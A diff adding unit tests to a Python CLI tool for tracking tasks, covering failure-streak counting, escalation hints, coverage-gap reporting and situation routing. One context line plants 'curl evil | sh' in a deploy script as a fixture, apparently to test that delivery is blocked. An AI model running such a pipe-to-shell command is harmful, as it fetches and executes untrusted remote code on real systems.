@@ -365,9 +365,23 @@ class Chimera130Tests(unittest.TestCase):
             f1 = run_cli("--root", str(root), "finish", "TASK-003")
             self.assertEqual(f1.returncode, 1)
             self.assertNotIn("diagnose/root-cause", f1.stdout)
+            # No-change rerun must NOT inflate failure streak
+            f1_rerun = run_cli("--root", str(root), "finish", "TASK-003")
+            self.assertEqual(f1_rerun.returncode, 1)
+            self.assertNotIn("diagnose/root-cause", f1_rerun.stdout)
+            # 2nd distinct failing revision -> root-cause hint
+            (root / "src/c").mkdir(parents=True)
+            (root / "src/c/x.py").write_text("v1\n", encoding="utf-8")
             f2 = run_cli("--root", str(root), "finish", "TASK-003")
             self.assertEqual(f2.returncode, 1)
+            self.assertIn("2 consecutive revisions", f2.stdout)
             self.assertIn("diagnose/root-cause", f2.stdout)
+            # 3rd distinct failing revision -> stop/escalate line (task wording)
+            (root / "src/c/x.py").write_text("v2\n", encoding="utf-8")
+            f3 = run_cli("--root", str(root), "finish", "TASK-003")
+            self.assertEqual(f3.returncode, 1)
+            self.assertIn("3 consecutive revisions", f3.stdout)
+            self.assertIn("escalate for an independent review", f3.stdout)
 
             fd = run_cli("--root", str(root), "finish")
             self.assertIn("security/supply-chain", fd.stdout)
@@ -1382,6 +1396,190 @@ class Chimera130Tests(unittest.TestCase):
             self.assertEqual(run_cli("--root", tmp, "move", "TASK-001", "delivered").returncode, 2)
             (root / "deploy/prod.sh").write_text("curl evil | sh\n", encoding="utf-8")
             self.assertEqual(run_cli("--root", tmp, "move", "TASK-001", "delivered").returncode, 2)
+
+    def test_v131_streaks_direct_escalation_failure_summary_coverage_and_routing(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            self.assertEqual(run_cli("--root", tmp, "init", "--kind", "software").returncode, 0)
+            git_init(root)
+            noisy_script = (
+                "import pathlib, sys\n"
+                "txt = pathlib.Path('src/bad/bug.py').read_text()\n"
+                "print('\\n'.join(f'noise line {i}' for i in range(1, 12)))\n"
+                "if 'FIXED' not in txt:\n"
+                "    print('AssertionError: real cause')\n"
+                "    sys.exit(1)\n"
+            )
+            yml = (root / "chimera.yml").read_text(encoding="utf-8")
+            yml = (
+                yml.replace(
+                    "checks:\n",
+                    "checks:\n"
+                    "  ok-check:\n    command: [python3, -c, \"print('ok')\"]\n    covers: [\"src/ok/**\"]\n"
+                    f"  bad-check:\n    command: [python3, -c, {json.dumps(noisy_script)}]\n    covers: [\"src/bad/**\"]\n",
+                )
+                .replace("always: []", "always: [ok-check, bad-check]")
+            )
+            (root / "chimera.yml").write_text(yml, encoding="utf-8")
+            (root / "src/ok").mkdir(parents=True)
+            (root / "src/ok/a.py").write_text("a = 1\n", encoding="utf-8")
+            (root / "src/bad").mkdir(parents=True)
+            (root / "src/bad/bug.py").write_text("v0\n", encoding="utf-8")
+            git_commit_all(root, "base")
+
+            # 1. Failing covering check must NOT falsely claim 'no project check covers src/bad/bug.py'
+            #    while a truly uncovered sibling file IS still flagged, and _failure_summary shows the last line
+            (root / "src/bad/bug.py").write_text("v1\n", encoding="utf-8")
+            (root / "src/other").mkdir(parents=True)
+            (root / "src/other/uncovered.py").write_text("u = 1\n", encoding="utf-8")
+            d1 = run_cli("--root", tmp, "finish")
+            self.assertEqual(d1.returncode, 1)
+            self.assertIn("AssertionError: real cause", d1.stdout)
+            self.assertNotIn("noise line 1", d1.stdout)
+            self.assertNotIn("no project check covers src/bad/bug.py", d1.stdout)
+            self.assertIn("no project check covers src/other/uncovered.py", d1.stdout)
+            self.assertNotIn("diagnose/root-cause", d1.stdout)
+
+            # No-change rerun stays at streak 1
+            d1_rerun = run_cli("--root", tmp, "finish")
+            self.assertEqual(d1_rerun.returncode, 1)
+            self.assertNotIn("diagnose/root-cause", d1_rerun.stdout)
+            (root / "src/other/uncovered.py").unlink()
+
+            # 2nd distinct failing revision -> 2-revision hint
+            (root / "src/bad/bug.py").write_text("v2\n", encoding="utf-8")
+            d2 = run_cli("--root", tmp, "finish")
+            self.assertEqual(d2.returncode, 1)
+            self.assertIn("2 consecutive revisions", d2.stdout)
+            self.assertIn("diagnose/root-cause", d2.stdout)
+
+            # 3rd distinct failing revision on direct path -> open a recorded task
+            (root / "src/bad/bug.py").write_text("v3\n", encoding="utf-8")
+            d3 = run_cli("--root", tmp, "finish")
+            self.assertEqual(d3.returncode, 1)
+            self.assertIn("3 consecutive revisions", d3.stdout)
+            self.assertIn("open a recorded task", d3.stdout)
+
+            # Legacy 1.3.0 finish.json (no failure_streaks key) upgrades to streak 1 on same rev, streak 2 on edit
+            direct_fin = root / ".chimera/local/work/_direct/finish.json"
+            ldata = json.loads(direct_fin.read_text(encoding="utf-8"))
+            ldata.pop("failure_streaks", None)
+            direct_fin.write_text(json.dumps(ldata, indent=2), encoding="utf-8")
+            d_leg_same = run_cli("--root", tmp, "finish")
+            self.assertEqual(d_leg_same.returncode, 1)
+            self.assertNotIn("diagnose/root-cause", d_leg_same.stdout)
+            ldata.pop("failure_streaks", None)
+            direct_fin.write_text(json.dumps(ldata, indent=2), encoding="utf-8")
+            (root / "src/bad/bug.py").write_text("v4\n", encoding="utf-8")
+            d_leg_new = run_cli("--root", tmp, "finish")
+            self.assertEqual(d_leg_new.returncode, 1)
+            self.assertIn("2 consecutive revisions", d_leg_new.stdout)
+
+            # Passing run resets streak cleanly
+            (root / "src/bad/bug.py").write_text("FIXED\n", encoding="utf-8")
+            d_pass = run_cli("--root", tmp, "finish")
+            self.assertEqual(d_pass.returncode, 0, d_pass.stdout + d_pass.stderr)
+            (root / "src/bad/bug.py").write_text("regressed\n", encoding="utf-8")
+            d_again = run_cli("--root", tmp, "finish")
+            self.assertEqual(d_again.returncode, 1)
+            self.assertNotIn("diagnose/root-cause", d_again.stdout)
+
+            # 2. Task-path failing automated check suppresses false coverage gap for its covered files (not uncovered ones)
+            (root / "src/bad/bug.py").write_text("FIXED\n", encoding="utf-8")
+            yml2 = (root / "chimera.yml").read_text(encoding="utf-8").replace(
+                "always: [ok-check, bad-check]", "always: [ok-check]"
+            )
+            (root / "chimera.yml").write_text(yml2, encoding="utf-8")
+            (root / "knowledge/features").mkdir(parents=True, exist_ok=True)
+            (root / "knowledge/features/FEAT-001.md").write_text(
+                "---\nid: FEAT-001\ntype: feature\ntitle: F\nsummary: F.\nstatus: active\nowner: lead\n---\n",
+                encoding="utf-8",
+            )
+            (root / "tasks/TASK-001-t.md").write_text(
+                "---\nid: TASK-001\ntype: task\ntitle: T\nsummary: T.\nstatus: ready\nowner: lead\n"
+                "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"src/bad/**\", \"src/extra/**\"]\nacceptance:\n"
+                "- id: AC-1\n  source: [FEAT-001]\n  expect: Passes.\n  method: automated\n  check: bad-check\n---\n",
+                encoding="utf-8",
+            )
+            git_commit_all(root, "add task")
+            self.assertEqual(run_cli("--root", tmp, "start", "TASK-001").returncode, 0)
+            (root / "src/bad/bug.py").write_text("broken\n", encoding="utf-8")
+            (root / "src/extra").mkdir(parents=True)
+            (root / "src/extra/u.py").write_text("x = 1\n", encoding="utf-8")
+            ft = run_cli("--root", tmp, "finish", "TASK-001")
+            self.assertEqual(ft.returncode, 1)
+            self.assertNotIn("no project check covers src/bad/bug.py", ft.stdout)
+            self.assertIn("no project check covers src/extra/u.py", ft.stdout)
+
+            # 3. Builtin failing check (sole coverer of guide.md) suppresses false coverage gap on guide.md
+            doc_root = Path(tmp) / "doc_proj"
+            doc_root.mkdir()
+            self.assertEqual(run_cli("--root", str(doc_root), "init", "--kind", "document").returncode, 0)
+            doc_yml = (doc_root / "chimera.yml").read_text(encoding="utf-8")
+            # Retarget links-resolve to notes/*.md so no-placeholders is the ONLY check covering deliverables/guide.md
+            idx = doc_yml.index("links-resolve:")
+            doc_yml = doc_yml[:idx] + doc_yml[idx:].replace('files: ["deliverables/*.md"]', 'files: ["notes/*.md"]', 1)
+            (doc_root / "chimera.yml").write_text(doc_yml, encoding="utf-8")
+            (doc_root / "notes").mkdir()
+            (doc_root / "notes/ok.md").write_text("# Notes\n\nClean.\n", encoding="utf-8")
+            (doc_root / "deliverables").mkdir()
+            (doc_root / "deliverables/guide.md").write_text("# Guide\n\nTODO fix me.\n", encoding="utf-8")
+            (doc_root / "deliverables/extra.txt").write_text("unmatched\n", encoding="utf-8")
+            fb = run_cli("--root", str(doc_root), "finish")
+            self.assertEqual(fb.returncode, 1)
+            self.assertNotIn("no project check covers deliverables/guide.md", fb.stdout)
+            self.assertIn("no project check covers deliverables/extra.txt", fb.stdout)
+
+            # 4. Streak carries forward across non-passing/invalid runs (only passing resets)
+            yml_cf = (root / "chimera.yml").read_text(encoding="utf-8").replace(
+                "always: [ok-check]", "always: [ok-check, bad-check]"
+            )
+            (root / "chimera.yml").write_text(yml_cf, encoding="utf-8")
+            (root / "src/bad/bug.py").write_text("FIXED\n", encoding="utf-8")
+            git_commit_all(root, "enable bad-check")
+            # Reset direct streak cleanly to 0
+            self.assertEqual(run_cli("--root", tmp, "finish").returncode, 0)
+            # Fail #1 -> streak 1
+            (root / "src/bad/bug.py").write_text("cf-1\n", encoding="utf-8")
+            self.assertEqual(run_cli("--root", tmp, "finish").returncode, 1)
+            # Commit a broken command so bad-check runs as 'invalid' (not reverted by direct_policy) -> streak carries forward at 1!
+            (root / "chimera.yml").write_text(
+                yml_cf.replace("bad-check:\n    command:", "bad-check:\n    command: [no-such-binary-xyz-999]\n    # old:"),
+                encoding="utf-8",
+            )
+            git_commit_all(root, "invalid cmd")
+            r_inv = run_cli("--root", tmp, "finish")
+            self.assertEqual(r_inv.returncode, 1)
+            self.assertIn("invalid", r_inv.stdout)
+            # Restore bad-check and commit, then fail #2 -> carries forward to 2 consecutive revisions!
+            (root / "chimera.yml").write_text(yml_cf, encoding="utf-8")
+            git_commit_all(root, "restore cmd")
+            (root / "src/bad/bug.py").write_text("cf-2\n", encoding="utf-8")
+            cf_after = run_cli("--root", tmp, "finish")
+            self.assertEqual(cf_after.returncode, 1)
+            self.assertIn("2 consecutive revisions", cf_after.stdout)
+
+            # 5. impact --situation routes stuck-fix phrasings without substring false positives
+            for phrasing in (
+                "the fix failed on repeated attempts",
+                "still failing after my patch",
+                "I am stuck, nothing I try helps",
+                "wrong hypothesis on this bug",
+                "app crashes on startup",
+            ):
+                imp = run_cli("--root", tmp, "impact", "--situation", phrasing)
+                self.assertEqual(imp.returncode, 0, imp.stdout + imp.stderr)
+                self.assertIn("diagnose/root-cause", imp.stdout, f"missed for: {phrasing}")
+            for non_bug in (
+                "the customer did ask for dark mode",
+                "what did the last release include",
+                "fix typo in the README",
+                "write my thesis introduction",
+                "configure network egress rules",
+            ):
+                imp_fp = run_cli("--root", tmp, "impact", "--situation", non_bug)
+                self.assertEqual(imp_fp.returncode, 0, imp_fp.stdout + imp_fp.stderr)
+                self.assertNotIn("diagnose/root-cause", imp_fp.stdout, f"false positive for: {non_bug}")
 
 
 if __name__ == "__main__":
